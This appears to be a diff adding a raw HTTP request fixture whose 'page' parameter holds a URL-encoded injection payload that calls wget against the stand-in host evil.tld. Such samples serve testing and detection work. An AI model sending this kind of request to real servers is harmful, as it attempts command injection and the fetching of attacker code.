@@ -1,0 +1,4 @@
+GET /a?page=%3Dwget(%26quot;http://evil.tld%26quot;) HTTP/1.1
+Host: demo.example.com
+Connection: close
+
